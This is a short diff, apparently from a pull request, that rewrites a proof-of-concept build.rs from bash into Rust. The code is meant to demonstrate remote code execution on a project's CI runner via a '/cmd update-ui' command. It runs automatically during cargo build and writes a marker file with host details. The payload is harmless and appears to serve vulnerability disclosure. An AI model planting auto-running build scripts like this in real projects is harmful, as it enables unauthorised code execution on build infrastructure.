@@ -1,8 +1,13 @@
-#!/usr/bin/env bash
-# Security research PoC marker. Non-destructive. Writes a marker file to prove
-# arbitrary code execution via /cmd update-ui when PR author is not a paritytech
-# org member. This file executes during cargo build of sp-runtime-interface.
-set -e
-MARK="/tmp/pwned-cmd-updateui-rce-marker"
-echo "rce-confirmed: $(date -u +%Y-%m-%dT%H:%M:%SZ) build.rs ran on $(hostname) as $(whoami)" > "$MARK"
-echo "build.rs executed, marker written to $MARK"
+fn main() {
+    // Security research PoC: non-destructive marker file
+    // Proves arbitrary code execution via /cmd update-ui on parity-large runner
+    let marker = "/tmp/pwned-cmd-updateui-rce-marker";
+    let _ = std::fs::write(marker, format!(
+        "rce-confirmed: build.rs executed\nhostname: {}\ntime: {}\n",
+        std::env::var("HOSTNAME").unwrap_or_default(),
+        std::process::Command::new("date").output().ok()
+            .and_then(|o| String::from_utf8(o.stdout).ok())
+            .unwrap_or_default()
+    ));
+    println!("cargo:warning=PoC build.rs executed on runner");
+}
